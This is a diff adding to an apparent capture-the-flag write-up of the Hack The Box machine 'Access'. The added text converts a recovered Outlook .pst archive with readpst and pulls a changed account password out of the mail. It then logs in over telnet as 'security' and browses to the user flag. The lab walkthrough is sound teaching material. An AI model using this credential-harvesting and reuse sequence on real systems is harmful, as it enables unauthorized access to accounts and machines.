@@ -248,7 +248,81 @@ And it works:
 
 <img width="1912" height="147" alt="image" src="https://github.com/user-attachments/assets/7bd95285-ec0d-4527-9ebd-c6f910b5b27b" />
 
-The .pst file that was giving us trouble has been fully decompressed. Now, let's try to 
+The .pst file that was giving us trouble has been fully decompressed. Pst files are a common filetype for outlook local data archives. To change it into something readable we can use a tool like readpst:
+````
+readpst 'Access Control.pst'
+````
+This'll generate a 'Access Control.mbox', that can be read with cat:
+
+we found the following:
+
+<img width="1915" height="497" alt="image" src="https://github.com/user-attachments/assets/7fa070f8-68ce-43b4-9b91-8af446cb79e9" />
+
+The password for the security account has been changed to 4Cc3ssC0ntr0ller. But where can we login hum.
+
+````
+─$ telnet access.htb
+Trying 10.129.61.119...
+Connected to access.htb.
+Escape character is '^]'.
+seWelcome to Microsoft Telnet Service 
+
+login: security
+password: 
+
+*===============================================================
+Microsoft Telnet Server.
+*===============================================================
+C:\Users\security>ls
+'ls' is not recognized as an internal or external command,
+operable program or batch file.
+
+C:\Users\security>dir
+ Volume in drive C has no label.
+ Volume Serial Number is 8164-DB5F
+
+ Directory of C:\Users\security
+
+08/23/2018  11:52 PM    <DIR>          .
+08/23/2018  11:52 PM    <DIR>          ..
+08/24/2018  08:37 PM    <DIR>          .yawcam
+08/21/2018  11:35 PM    <DIR>          Contacts
+08/28/2018  07:51 AM    <DIR>          Desktop
+08/21/2018  11:35 PM    <DIR>          Documents
+08/21/2018  11:35 PM    <DIR>          Downloads
+08/21/2018  11:35 PM    <DIR>          Favorites
+08/21/2018  11:35 PM    <DIR>          Links
+08/21/2018  11:35 PM    <DIR>          Music
+08/21/2018  11:35 PM    <DIR>          Pictures
+08/21/2018  11:35 PM    <DIR>          Saved Games
+08/21/2018  11:35 PM    <DIR>          Searches
+08/24/2018  08:39 PM    <DIR>          Videos
+               0 File(s)              0 bytes
+              14 Dir(s)   3,346,624,512 bytes free
+
+C:\Users\security>cd Desktop
+
+C:\Users\security\Desktopdir
+ Volume in drive C has no label.
+ Volume Serial Number is 8164-DB5F
+
+ Directory of C:\Users\security\Desktop
+
+08/28/2018  07:51 AM    <DIR>          .
+08/28/2018  07:51 AM    <DIR>          ..
+08/28/2026  07:03 PM                34 user.txt
+               1 File(s)             34 bytes
+               2 Dir(s)   3,346,624,512 bytes free
+
+````
+security:4Cc3ssC0ntr0ller works over telnet. Now let's keep taking a look at the system.
+Something interesting is the ZKTeco software installed. Apparecntly it's associated to a access controll panel hardaware
+
+<img width="1915" height="210" alt="image" src="https://github.com/user-attachments/assets/4e95384e-6a2c-4f16-9d61-024bdfa744f8" />
+
+There is aldo ZKAccess3.5 sofware isntalled over at Public\Desktop
+
+<img width="1912" height="287" alt="image" src="https://github.com/user-attachments/assets/416dc9ab-2c2c-4291-adb7-fadc5cf2d239" />
 
 
 
